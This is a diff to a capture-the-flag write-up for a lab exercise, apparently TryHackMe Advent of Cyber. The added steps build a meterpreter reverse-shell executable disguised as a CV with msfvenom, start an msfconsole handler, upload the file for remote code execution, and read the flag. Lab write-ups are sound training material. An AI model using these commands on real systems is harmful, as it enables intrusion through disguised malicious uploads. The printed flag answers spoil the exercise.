@@ -20,7 +20,27 @@ Answer: `SantaSideKick2`
 
 > What is the value of the flag stored in the HR Elf's Documents directory?
 
-![](https://github.com/AtomicMaya/knowledge-base/blob/main/writeup_resources/aoc4/day15/3.png?raw=true)
+We start by using `msfvenom` to create a malicious executable: `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=$IP LPORT="4321" -f exe -o cv-maya.exe`
+
+![](https://github.com/AtomicMaya/knowledge-base/blob/main/writeup_resources/aoc4/day15/3.1.png?raw=true)
+
+We then tell the shell to create a reverse shell handler, with automatic meterpreter elevation:
+
+`sudo msfconsole -q -x "use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter/reverse_tcp; set LHOST $IP; set LPORT '4231'; exploit"`
+
+![](https://github.com/AtomicMaya/knowledge-base/blob/main/writeup_resources/aoc4/day15/3.2.png?raw=true)
+
+We then upload our "CV" to the platform:
+
+![](https://github.com/AtomicMaya/knowledge-base/blob/main/writeup_resources/aoc4/day15/3.3.png?raw=true)
+
+The "CV" gets executed, leading us to a meterpreter session:
+
+![](https://github.com/AtomicMaya/knowledge-base/blob/main/writeup_resources/aoc4/day15/3.4.png?raw=true)
+
+We situate ourselves and then navigate to the target directory to get the flag:
+
+![](https://github.com/AtomicMaya/knowledge-base/blob/main/writeup_resources/aoc4/day15/3.5.png?raw=true)
 
 Answer: `THM{Naughty.File.Uploads.Can.Get.You.RCE}`
 
